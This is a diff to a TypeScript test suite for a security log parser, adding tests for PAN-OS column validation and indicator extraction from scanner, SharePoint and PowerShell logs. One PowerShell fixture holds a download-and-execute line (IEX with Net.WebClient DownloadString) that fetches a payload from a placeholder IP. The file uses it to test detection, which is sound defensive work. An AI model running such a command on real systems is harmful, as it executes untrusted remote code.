@@ -4718,7 +4718,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 463;    // may only grow
+  const FIXED_FLOOR = 467;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -11541,6 +11541,102 @@ const covered = new Set<string>();
   }));
   ok(String(spare?.parserUsed) === "cloudtrail",
     `3eg: an unrelated poisoned field does not cost the vendor (got ${spare?.parserUsed})`);
+}
+
+// ── 3eh. A positional column trusted by index, and indicators suppressed ────
+{
+  // ── PAN-OS column 31 ──────────────────────────────────────────────────────
+  // The parser's own note says each of these late columns is "VALIDATED before
+  // it is used rather than trusted by index alone: if a firmware revision shifts
+  // the layout, the field is omitted instead of being labelled as something it
+  // is not." `severity` is checked against PAN-OS's five words and `threatid`
+  // against being a bare number — and `misc`, the URL/filename column, was not
+  // checked at all. Column 31 is `misc` on THREAT/WILDFIRE but a byte count on
+  // TRAFFIC, so a TRAFFIC record put `8452` into fields.requestUrl and into the
+  // message as `uri=8452`. Nine corpus records carried a non-URL there.
+  const panTraffic = "Jul  2 10:15:42 PA-3220 1,2026/07/02 10:15:42,013201001234,TRAFFIC,end,2561,"
+    + "2026/07/02 10:15:42,192.168.10.55,203.0.113.20,10.0.0.1,203.0.113.20,Allow-Web,,,ssl,vsys1,"
+    + "Trust,Untrust,ae1.10,ae2,Log-Forwarding,2026/07/02 10:15:42,105432,1,52344,443,45231,443,"
+    + "0x400000,tcp,allow,8452,4123,4329,42,2026/07/02 10:14:20,15,computer-and-internet-info,0,"
+    + "7233992456,0x0,192.168.0.0-192.168.255.255,United States,0,21,21,tcp-fin,0,0,0,0,,PA-3220,from-policy";
+  const t: any = parseLogLine(panTraffic);
+  ok(String(t?.parserUsed) === "paloalto", `3eh: the TRAFFIC record still parses (got ${t?.parserUsed})`);
+  ok(t?.fields?.requestUrl === undefined,
+    `3eh: a byte count from a TRAFFIC record is not a requestUrl (got ${JSON.stringify(t?.fields?.requestUrl)})`);
+  ok(!/uri=8452/.test(String(t?.message)),
+    `3eh: …and does not reach the message as a uri (${JSON.stringify(String(t?.message).slice(0, 90))})`);
+
+  // A URL in that column is still read — this validated a field, it did not
+  // disable it. PAN-OS writes the URL without a scheme.
+  const panUrl = "<14>Jul 02 14:24:05 PA-3220 1,2026/07/02 14:24:05,013201001234,THREAT,url,2561,"
+    + "2026/07/02 14:24:05,10.20.30.40,151.101.1.69,10.0.0.1,151.101.1.69,Allow-Web,,,web-browsing,"
+    + "vsys1,trust,untrust,ethernet1/2,ethernet1/1,Log-Forwarding,2026/07/02 14:24:05,98765,1,51234,"
+    + "443,0,0,0x400000,tcp,block-url,\"malware-site.example.com/payload.exe\",(9999),malware,"
+    + "informational,client-to-server,112233,0x0,United States,10.0.0.0-10.255.255.255,0";
+  const u: any = parseLogLine(panUrl);
+  ok(String(u?.fields?.requestUrl ?? "").includes("malware-site.example.com/payload.exe"),
+    `3eh: a real URL in misc still reaches requestUrl (got ${JSON.stringify(u?.fields?.requestUrl)})`);
+
+  // On a WILDFIRE verdict the same column is the FILE that was submitted, and a
+  // file name is not a URL that was requested — it has its own column.
+  const panWf = "Jul  2 10:46:33 PA-3220 1,2026/07/02 10:46:33,013201001234,THREAT,wildfire,2561,"
+    + "2026/07/02 10:46:33,10.0.0.90,203.0.113.150,10.0.0.1,203.0.113.150,Allow-Web,bwilson,,"
+    + "web-browsing,vsys1,Trust,Untrust,ae1.10,ae2,Log-Forwarding,2026/07/02 10:46:33,106400,1,"
+    + "52999,80,45300,80,0x400000,tcp,allow,\"invoice.exe\",Windows Executable(52020),any,"
+    + "informational,client-to-server,7233993400,0x0,United States,192.168.0.0-192.168.255.255,0,,"
+    + "0,malicious,,,,,,,,0,0,0,0,0,,PA-3220,,,,,0,,0,,N/A,malware,AppThreat-8790-8324,0x0";
+  const w: any = parseLogLine(panWf);
+  ok(String(w?.fields?.fileName ?? "").includes("invoice.exe"),
+    `3eh: a WILDFIRE file name goes to fileName (got ${JSON.stringify(w?.fields?.fileName)})`);
+  ok(!String(w?.fields?.requestUrl ?? "").includes("invoice.exe"),
+    `3eh: …and not to requestUrl (got ${JSON.stringify(w?.fields?.requestUrl)})`);
+
+  // ── A parser publishing one indicator suppressed the sweep ────────────────
+  // `if (result.iocs == null)` meant any parser-published indicator turned the
+  // post-parse sweep off completely. Six vulnerability scanners publish the
+  // package hash, so the CVE — the indicator on a vulnerability finding — was
+  // dropped.
+  const trivy: any = parseLogLine(JSON.stringify({
+    SchemaVersion: 2, ArtifactName: "acme/payments-api:1.4.2", ArtifactType: "container_image",
+    Results: [{ Target: "acme/payments-api:1.4.2 (debian 12.5)", Class: "os-pkgs", Type: "debian",
+      Vulnerabilities: [{ VulnerabilityID: "CVE-2024-2961", PkgName: "libc6",
+        InstalledVersion: "2.36-9+deb12u4", Severity: "HIGH",
+        Title: "glibc: iconv buffer overflow",
+        Digest: "sha256:4f1a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f8" }] }],
+  }));
+  const tIocs = (trivy?.iocs ?? []).map(String);
+  ok(tIocs.some((s: string) => s === "cve:CVE-2024-2961"),
+    `3eh: a scanner's CVE survives alongside the hash it publishes (${JSON.stringify(tIocs)})`);
+
+  // …and a SharePoint sharing event keeps both the document that left and the
+  // actor the sweep finds.
+  const sp: any = parseLogLine(JSON.stringify({
+    CreationTime: "2026-07-21T09:45:33", Id: "e5f6a7b8-c9d0-1e2f-3a4b-5c6d7e8f9012",
+    Operation: "AnonymousLinkCreated", RecordType: 14, UserId: "jdoe@example.com",
+    Workload: "SharePoint", ClientIP: "203.0.113.55",
+    ObjectId: "https://example.sharepoint.com/sites/finance/Shared Documents/Q3-Forecast.xlsx",
+    SiteUrl: "https://example.sharepoint.com/sites/finance", SourceFileName: "Q3-Forecast.xlsx",
+  }));
+  const spIocs = (sp?.iocs ?? []).map(String);
+  ok(spIocs.some((s: string) => s.includes("Q3-Forecast.xlsx")),
+    `3eh: the document that left the tenant is an indicator (${JSON.stringify(spIocs)})`);
+  ok(spIocs.some((s: string) => s === "email:jdoe@example.com"),
+    `3eh: …and the sweep still contributes alongside it`);
+  // The space is encoded, so what is published is a URL that can be fetched.
+  ok(spIocs.some((s: string) => s.includes("%20") && !/ /.test(s)),
+    `3eh: …with its spaces encoded rather than left mid-URL`);
+  // The site URL is a strict prefix of the document URL, so it is not a second
+  // observable — the merge drops it as the fragment rule requires.
+  ok(!spIocs.includes("url:https://example.sharepoint.com/sites/finance"),
+    `3eh: …and the site it lives in is not published as a separate indicator`);
+
+  // The fragment rule itself: a message truncated mid-URL must not mint one.
+  const ps: any = parseLogLine("<134>Sep  9 10:12:03 WS-9 Microsoft-Windows-PowerShell[4104]: "
+    + "Creating Scriptblock text (1 of 1): IEX (New-Object Net.WebClient)"
+    + ".DownloadString('http://203.0.113.5/payload.ps1')");
+  const psIocs = (ps?.iocs ?? []).map(String);
+  ok(!psIocs.some((s: string) => /^url:https?:\/\/[\d.]+$/.test(s) || s === "url:http://203.0"),
+    `3eh: a URL cut by a message length cap is not published as an indicator (${JSON.stringify(psIocs)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
